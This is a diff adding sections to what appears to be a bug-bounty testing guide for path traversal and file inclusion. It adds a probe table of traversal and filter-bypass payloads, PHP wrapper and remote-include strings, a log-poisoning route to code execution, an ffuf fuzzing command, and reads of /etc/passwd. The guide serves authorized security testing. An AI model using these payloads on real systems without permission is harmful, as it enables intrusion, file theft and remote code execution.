@@ -215,6 +215,44 @@ Test search order with candidate marker files or filesystem traces. Trigger the 
 5. Use minimal PoCs and hard evidence (hashes, paths). Avoid noisy DoS against filesystems
 6. When direct execution is blocked, enumerate internal search paths before assuming the write is low impact
 
+## Probe → signal
+
+Parameters named `file`, `path`, `template`, `page`, `lang`, `doc`, `download`,
+`attachment`, `include`, `folder`, `img`, and archive/import features.
+
+| Probe | Vulnerable signal |
+|---|---|
+| `../../../../etc/hostname` (Linux), `..\..\..\windows\win.ini` | file content in the response |
+| Depth unknown: repeat `../` up to 10; absolute path `/etc/hostname` | content at some depth |
+| Filters: `....//`, `..%2f`, `%2e%2e%2f`, `..%252f`, `..%c0%af`, `..%ef%bc%8f`, `..;/` (Tomcat), `/./`, mixed `..\/` | stripped-once or decoded-later filters bypassed |
+| Forced suffix (`.pdf` appended): `%00` (old PHP/Java), path truncation, `?`/`#` in URL-based loaders | suffix neutralised |
+| Allowed prefix required: `/var/www/files/../../../etc/hostname`, `files/....//....//etc/hostname` | prefix check only |
+| PHP wrappers: `php://filter/convert.base64-encode/resource=index.php`, `data://`, `expect://`, `phar://` | source disclosure / code execution |
+| Remote include (RFI): `http://<your-host>/x.txt` | your file fetched/included (check `allow_url_include`) |
+| Log/session poisoning (LFI → RCE): inject PHP into a log/session, include it | execution — **only with permission**; otherwise stop at LFI |
+| Write variants: upload/extract/export with `../` in the name | file written outside the intended dir |
+
+Wordlist: `/usr/share/seclists/Fuzzing/LFI/LFI-Jhaddix.txt` via `ffuf -w ... -u 'https://t/download?file=FUZZ' -mr 'root:|\[fonts\]'`.
+
+## Real-world patterns
+
+`search_disclosed_reports(query="arbitrary file read <feature>", vuln_class="path_traversal")`:
+
+- GitLab #827052, #1439593, #1132378 — arbitrary file read through uploads, bulk imports and project import ($16k–$29k).
+- HackerOne #1858574 — ImageMagick CVE-2022-44268 arbitrary file leak.
+- Mozilla #2995025 — VPN client RCE via file write and path traversal.
+- PortSwigger #2424815 — path traversal in `/cms/audioitems`.
+
+## Proof standard (Baz)
+
+- Read a harmless file (`/etc/hostname`, `/etc/passwd`, `C:\Windows\win.ini`); for impact, read **one** application file that shows sensitivity (config with secrets masked) — `exploitation/post_exploitation` file-read rules.
+- `evidence_steps` http step with `expect` on file content (`root:x:0:0`).
+
+## Triage reality
+
+- Rejected: traversal confined to a public static directory, reading files already public.
+- Paid: arbitrary file read on the server (higher with secrets/source), file write anywhere (often critical), RCE via wrappers/poisoning.
+
 ## Summary
 
 Eliminate user-controlled paths where possible. Otherwise, resolve to canonical paths and enforce allowlists, forbid remote schemes, and lock down interpreters and extractors. Normalize consistently at the boundary closest to IO.
